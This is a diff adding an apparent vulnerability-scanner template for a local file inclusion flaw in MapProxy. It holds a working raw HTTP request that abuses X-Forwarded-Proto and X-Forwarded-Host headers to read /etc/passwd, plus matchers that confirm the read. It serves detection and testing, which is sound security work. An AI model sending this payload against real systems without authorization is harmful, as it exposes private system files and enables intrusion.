@@ -1,0 +1,32 @@
+id: mapproxy-file-read
+info:
+  name: MapProxy - Local File Inclusion
+  severity: high
+  tags:
+  - mapproxy
+  - oss
+  - lfi
+  - misconfig
+  - vuln
+requests:
+- raw:
+  - 'GET {{path}}?wms_capabilities&type=external HTTP/1.1
+
+    Host: {{Hostname}}
+
+    X-Forwarded-Proto: file
+
+    X-Forwarded-Host: ///etc/passwd#.xml
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: and
+    regex:
+    - 'root:.*:0:0:'
+    - MapProxy
+  - type: status
+    status:
+    - 200
